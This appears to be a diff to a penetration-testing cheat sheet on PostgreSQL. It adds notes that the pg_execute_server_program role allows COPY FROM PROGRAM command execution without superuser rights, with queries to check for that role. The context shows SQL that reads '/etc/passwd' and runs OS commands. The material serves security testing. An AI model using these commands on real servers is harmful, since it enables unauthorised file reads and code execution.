@@ -1427,6 +1427,13 @@ psql -h <IP> -U postgres -d <DATABASE>
 # SELECT pg_read_file('/etc/passwd');   — read files (superuser)
 # COPY (SELECT '') TO PROGRAM 'id';    — command execution (superuser)
 
+# Superuser is not the only route: the pg_execute_server_program role grants COPY
+# ... FROM PROGRAM to a non-superuser app account. Check both:
+#   SELECT usesuper FROM pg_user WHERE usename=CURRENT_USER;
+#   SELECT pg_has_role(CURRENT_USER,'pg_execute_server_program','member');
+# COPY FROM PROGRAM runs as the postgres OS user with no HOME set — '~' does not
+# expand, so always use absolute paths in the program string.
+
 # RCE via COPY TO PROGRAM (if superuser):
 # CREATE TABLE cmd_exec(cmd_output text);
 # COPY cmd_exec FROM PROGRAM 'id';
